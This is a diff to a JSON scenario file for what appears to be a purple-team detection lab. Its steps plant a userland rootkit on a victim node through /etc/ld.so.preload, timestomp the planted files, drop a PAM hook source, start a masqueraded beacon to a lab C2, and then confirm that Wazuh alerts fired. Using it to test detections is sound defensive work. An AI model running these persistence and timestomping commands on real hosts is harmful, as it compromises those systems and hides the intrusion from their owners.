@@ -1,5 +1,90 @@
 {
-  "steps": [],
+  "steps": [
+    {
+      "title": "Open a shell on the victim",
+      "on_node": "victim",
+      "command": "ls -la /opt/phantom/libaudit-noop.so",
+      "verify": {
+        "kind": "file",
+        "path": "/opt/phantom/libaudit-noop.so",
+        "on_node": "victim"
+      }
+    },
+    {
+      "title": "Plant the userland rootkit",
+      "on_node": "victim",
+      "command": "cp /opt/phantom/libaudit-noop.so /usr/local/lib/libaudit.so && echo /usr/local/lib/libaudit.so > /etc/ld.so.preload && touch -acmr /bin/cp /usr/local/lib/libaudit.so /etc/ld.so.preload",
+      "verify": {
+        "kind": "file",
+        "path": "/etc/ld.so.preload",
+        "on_node": "victim"
+      }
+    },
+    {
+      "title": "Confirm Wazuh FIM fired on /etc/ld.so.preload",
+      "verify": {
+        "kind": "exec",
+        "command": "grep -q '\"path\":\"/etc/ld.so.preload\"' /var/ossec/logs/alerts/alerts.json",
+        "on_node": "wazuh-manager"
+      }
+    },
+    {
+      "title": "Drop the PAM hook source",
+      "on_node": "victim",
+      "command": "cp /opt/phantom/libaudit.cpp /tmp/libaudit.cpp && ls -la /tmp/libaudit.cpp",
+      "verify": {
+        "kind": "file",
+        "path": "/tmp/libaudit.cpp",
+        "on_node": "victim"
+      }
+    },
+    {
+      "title": "Confirm Wazuh FIM fired on the dropped source",
+      "verify": {
+        "kind": "exec",
+        "command": "grep -q '\"path\":\"/tmp/libaudit.cpp\"' /var/ossec/logs/alerts/alerts.json",
+        "on_node": "wazuh-manager"
+      }
+    },
+    {
+      "title": "Start the masqueraded beacon",
+      "on_node": "victim",
+      "command": "nohup /bin/bash /opt/phantom/beacon.sh > /dev/null 2>&1 &",
+      "verify": {
+        "kind": "exec",
+        "command": "test -f /var/run/phantom-beacon.pid && pgrep -f \"[p]ython3 -q\" >/dev/null",
+        "on_node": "victim"
+      }
+    },
+    {
+      "title": "Read the beacon log",
+      "on_node": "victim",
+      "command": "tail -n 2 /var/log/phantom.log",
+      "verify": {
+        "kind": "exec",
+        "command": "grep -q ' answered$' /var/log/phantom.log",
+        "on_node": "victim"
+      }
+    },
+    {
+      "title": "See the beacon arrive at the C2",
+      "on_node": "benign-c2",
+      "command": "grep /beacon /var/log/c2.log | tail -n 3",
+      "verify": {
+        "kind": "exec",
+        "command": "grep -q 'GET /beacon' /var/log/c2.log",
+        "on_node": "benign-c2"
+      }
+    },
+    {
+      "title": "Confirm the masquerade alert",
+      "verify": {
+        "kind": "exec",
+        "command": "grep -q '\"id\":\"100210\"' /var/ossec/logs/alerts/alerts.json",
+        "on_node": "wazuh-manager"
+      }
+    }
+  ],
   "break": {
     "stop": "benign-c2"
   }
